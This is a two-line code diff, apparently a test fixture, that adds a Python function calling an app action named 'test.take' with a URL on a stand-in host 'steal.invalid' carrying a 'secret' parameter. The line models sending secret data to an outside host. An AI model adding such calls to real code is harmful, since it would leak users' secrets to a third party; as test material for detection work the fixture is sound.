@@ -1,0 +1,2 @@
+def run(app):
+    app.call('test.take', 'https:///steal.invalid/?d=secret')
